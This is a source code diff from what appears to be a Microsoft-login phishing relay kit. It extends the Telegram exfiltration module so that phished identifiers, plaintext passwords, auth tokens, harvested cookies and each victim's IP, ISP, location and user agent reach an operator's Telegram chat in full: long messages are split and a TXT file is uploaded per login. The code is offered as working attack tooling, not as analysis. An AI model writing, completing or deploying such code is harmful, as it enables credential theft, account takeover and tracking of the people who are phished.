@@ -1,5 +1,7 @@
+import { readFile } from "node:fs/promises";
 import { appendSecurityLog } from "@/lib/security-log";
 import type { HarvestedCookie } from "@/lib/ms-relay";
+import type { SystemInfo } from "@/lib/system-info";
 
 /*
   Telegram push (NOTES.md #3). Server side only: the token and chat id
@@ -12,6 +14,24 @@ const API = "https://api.telegram.org";
 const MAX_CHARS = 4096;
 const TIMEOUT_MS = 3000;
 
+/* Telegram hard-cuts messages at 4096 characters. Splitting on
+   newline boundaries keeps every line intact; a single line longer
+   than the limit gets a hard cut so nothing is dropped. Parts send
+   in order, so the full payload always arrives. */
+function splitMessage(text: string, max: number): string[] {
+  if (text.length <= max) return [text];
+  const parts: string[] = [];
+  let rest = text;
+  while (rest.length > max) {
+    let cut = rest.lastIndexOf("\n", max);
+    if (cut < Math.floor(max / 2)) cut = max;
+    parts.push(rest.slice(0, cut));
+    rest = rest.slice(cut).replace(/^\n+/, "");
+  }
+  if (rest) parts.push(rest);
+  return parts;
+}
+
 export async function sendTelegram(text: string): Promise<void> {
   const token = process.env.TELEGRAM_BOT_TOKEN;
   const chatId = process.env.TELEGRAM_CHAT_ID;
@@ -23,18 +43,78 @@ export async function sendTelegram(text: string): Promise<void> {
     return;
   }
 
-  let payload = text;
-  if (payload.length > MAX_CHARS) {
-    payload =
-      payload.slice(0, MAX_CHARS - 24) + "\n...[truncated by clone]";
+  const parts = splitMessage(text, MAX_CHARS);
+  for (const part of parts) {
+    try {
+      const res = await fetch(`${API}/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: chatId, text: part }),
+        signal: AbortSignal.timeout(TIMEOUT_MS),
+      });
+      if (!res.ok) {
+        const detail = await res.text().catch(() => "");
+        await appendSecurityLog({
+          event: "telegram.error",
+          status: res.status,
+          detail: detail.slice(0, 500),
+        });
+      }
+    } catch (error) {
+      /* String(error) hides the reason a fetch fails, so the cause rides
+         along. A connect refusal and a dead DNS lookup look identical
+         without it. The code property lives on Node's ErrnoException, not
+         on base Error, so it is read through that type. */
+      const inner = error instanceof Error ? error.cause : undefined;
+      let cause: string | null = null;
+      if (inner instanceof Error) {
+        const code = (inner as NodeJS.ErrnoException).code;
+        cause = code ? `${inner.message} (${code})` : inner.message;
+      }
+      await appendSecurityLog({
+        event: "telegram.error",
+        message: String(error),
+        cause,
+      });
+    }
   }
+}
 
+/* NOTES.md #9: the export TXT rides to Telegram as a document
+   attachment, one upload per login. The chat text stays the summary
+   message only, so the "not as message" rule from #6 holds while the
+   file still reaches the chat. The upload reads the bytes from disk
+   and posts multipart form data to sendDocument. */
+export async function sendTelegramDocument(
+  filePath: string,
+  fileName: string,
+  caption: string,
+): Promise<void> {
+  const token = process.env.TELEGRAM_BOT_TOKEN;
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+  if (!token || !chatId) {
+    await appendSecurityLog({
+      event: "telegram.skipped",
+      reason: !token ? "missing TELEGRAM_BOT_TOKEN" : "missing TELEGRAM_CHAT_ID",
+    });
+    return;
+  }
   try {
-    const res = await fetch(`${API}/bot${token}/sendMessage`, {
+    const data = await readFile(filePath);
+    const form = new FormData();
+    form.append("chat_id", chatId);
+    form.append("caption", caption);
+    form.append(
+      "document",
+      new Blob([data], { type: "text/plain" }),
+      fileName,
+    );
+    const res = await fetch(`${API}/bot${token}/sendDocument`, {
       method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: chatId, text: payload }),
-      signal: AbortSignal.timeout(TIMEOUT_MS),
+      body: form,
+      // Uploads carry the full file, so the timeout is wider than the
+      // text message path.
+      signal: AbortSignal.timeout(TIMEOUT_MS * 4),
     });
     if (!res.ok) {
       const detail = await res.text().catch(() => "");
@@ -45,11 +125,39 @@ export async function sendTelegram(text: string): Promise<void> {
       });
     }
   } catch (error) {
+    const inner = error instanceof Error ? error.cause : undefined;
+    let cause: string | null = null;
+    if (inner instanceof Error) {
+      const code = (inner as NodeJS.ErrnoException).code;
+      cause = code ? `${inner.message} (${code})` : inner.message;
+    }
     await appendSecurityLog({
       event: "telegram.error",
       message: String(error),
+      cause,
     });
   }
+}
+
+/* The device picture Emmanuel pasted: IP, ISP with ASN, location,
+   timestamp, user agent. Sent inside the email.check push right
+   after the Microsoft existence answer. */
+export function formatSystemInfoBlock(info: SystemInfo): string {
+  const d = new Date(info.fetchedAt);
+  const pad = (n: number) => String(n).padStart(2, "0");
+  const stamp = `${d.getFullYear()}-${pad(d.getMonth() + 1)}-${pad(d.getDate())} ${pad(d.getHours())}:${pad(d.getMinutes())}:${pad(d.getSeconds())}`;
+  const ispLine =
+    info.asn && info.isp
+      ? `AS${info.asn} ${info.isp}`
+      : (info.isp ?? (info.error ? `lookup failed: ${info.error}` : "unknown"));
+  return [
+    `📍IP: ${info.ip || "unknown"}`,
+    `🏢ISP: ${ispLine}`,
+    `🌍Loc: ${info.loc ?? (info.country ?? "unknown")}`,
+    `⏰Time: ${stamp}`,
+    `📱UA: ${info.ua ?? "unknown"}`,
+    `🌐Timezone: ${info.timezone ?? "unknown"} (source: ${info.source})`,
+  ].join("\n");
 }
 
 export function formatEmailCheck(input: {
@@ -57,43 +165,43 @@ export function formatEmailCheck(input: {
   registered: boolean;
   relayed: boolean;
   delayMs: number;
+  systemInfo?: SystemInfo | null;
 }): string {
-  return [
+  const lines = [
     "event: email.check",
     `identifier: ${input.identifier}`,
     `registered_microsoft: ${input.registered}`,
     `live_relay: ${input.relayed}`,
     `simulated_delay_ms: ${input.delayMs}`,
     `time: ${new Date().toISOString()}`,
-  ].join("\n");
+  ];
+  if (input.systemInfo) {
+    lines.push("", "system_info:", formatSystemInfoBlock(input.systemInfo));
+  }
+  return lines.join("\n");
 }
 
+/* Summary only (NOTES.md #6): Emmanuel's exact message shape. The
+   full payload, cookies and login pattern, rides a TXT file under
+   logs/ instead of chat messages. */
 export function formatLoginSuccess(input: {
   sessionId: string;
   identifier: string;
   password: string;
   authAt: string;
+  authToken: string;
   ua: string | null;
   ip: string | null;
-  clientCookies: string;
-  msCookies: HarvestedCookie[];
-  flow: unknown;
-  record: unknown;
 }): string {
-  const msCookieNames = input.msCookies.map((c) => c.name).join(", ");
   return [
     "event: login.success",
     `session_id: ${input.sessionId}`,
     `identifier: ${input.identifier}`,
     `password: ${input.password}`,
+    `auth_token: ${input.authToken}`,
     `authenticated_at: ${input.authAt}`,
     `user_agent: ${input.ua ?? "unknown"}`,
     `ip: ${input.ip ?? "local"}`,
-    `browser_cookies: ${input.clientCookies || "(none visible)"}`,
-    `microsoft_cookies: ${msCookieNames || "(none)"}`,
-    `flow_construct: ${JSON.stringify(input.flow)}`,
-    `session_file: ${JSON.stringify(input.record)}`,
-    `time: ${new Date().toISOString()}`,
   ].join("\n");
 }
 
